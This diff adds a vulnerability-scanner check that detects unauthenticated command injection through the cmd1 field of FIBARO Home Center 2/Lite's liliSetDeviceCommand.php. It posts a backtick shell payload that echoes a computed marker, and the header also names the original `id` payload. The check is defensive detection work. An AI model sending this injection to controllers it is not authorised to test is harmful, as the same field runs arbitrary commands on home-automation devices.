@@ -1,0 +1,88 @@
+# FIBARO Home Center 2 / Lite < 4.140 — command injection in liliSetDeviceCommand.php
+#
+# /services/liliSetDeviceCommand.php builds a shell command line from the cmd1 form field without
+# sanitizing it, so a value between backticks runs on the controller, unauthenticated. Fixed in
+# firmware 4.140.
+#
+# Detection (QoD 75, benign proof): POST the form of the source check with
+# cmd1=`echo${IFS}NOCTIS$((A*B))` (A and B random) instead of `id${IFS}`. The request carries only
+# the multiplication; the reply must hold NOCTIS<A*B>, which proves a shell evaluated it. An echo
+# server returns the expression, not the product. Nothing is written to the device.
+#
+# No CVE is published for this flaw (the vendor advisory is the 4.140 release note).
+#
+# Source: OpenVAS/Greenbone NVT 2017/fibaro/gb_fibaro_home_center_rce_vuln.nasl (GPL-2.0-only).
+uid: 62db0092-8fe0-4077-8a05-27264d74dd57
+name: "FIBARO Home Center 2/Lite liliSetDeviceCommand.php command injection"
+description: |
+  FIBARO Home Center 2 and Home Center Lite controllers with firmware older than 4.140 pass the cmd1
+  field of /services/liliSetDeviceCommand.php to a shell without sanitizing it, so an unauthenticated
+  attacker who can reach the web interface runs commands on the controller.
+
+  The test posts the form the product's own web interface sends, with a cmd1 value that makes the shell
+  print a fixed word followed by the product of two random numbers. The request contains only the
+  multiplication, so the finding is reported when the computed product comes back in the reply, which
+  shows that the shell evaluated the expression. Nothing is written to the device.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [fibaro, home-center, iot, command-injection, rce, unauthenticated, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.fibaro.com/en/support/"
+  # OpenVAS/Greenbone NASL 2017/fibaro/gb_fibaro_home_center_rce_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(500, 999);
+      let b = rand_int(500, 999);
+      #{ a: "" + a, b: "" + b, marker: "NOCTIS" + (a * b) }
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: POST
+    path: "/services/liliSetDeviceCommand.php"
+    headers:
+      Content-Type: "application/x-www-form-urlencoded; charset=UTF-8"
+      X-Fibaro-Version: "2"
+      X-Requested-With: "XMLHttpRequest"
+    body: "deviceID=1&deviceName=&deviceType=&cmd1=`echo${IFS}NOCTIS$(({{p.a}}*{{p.b}}))`&cmd2=&roomID=1&roomName=&sectionID=&sectionName=&lang=en"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: probe
+
+  - id: verdict
+    action: script
+    store_as: ok
+    condition: "probe.status > 0"
+    code: |
+      let b = if type_of(probe.body) == "string" { probe.body } else { "" };
+      stridx(b, p.marker) >= 0
+
+  - id: report
+    action: match
+    source: ok
+    pattern: "^true$"
+    condition: "probe.status > 0"
+    on_match:
+      finding:
+        title: "FIBARO Home Center command injection in liliSetDeviceCommand.php"
+        description: "A POST to /services/liliSetDeviceCommand.php with a backtick expression in cmd1 made the controller's shell compute the product of two random numbers and return it (the request never contained the product), so the device runs commands taken from the request without authentication."
+        remediation: "Update the FIBARO Home Center 2 / Lite firmware to 4.140 or later, and do not expose the controller's web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /services/liliSetDeviceCommand.php cmd1=`echo${IFS}NOCTIS$(({{p.a}}*{{p.b}}))` returned {{p.marker}}"
+      stop: true
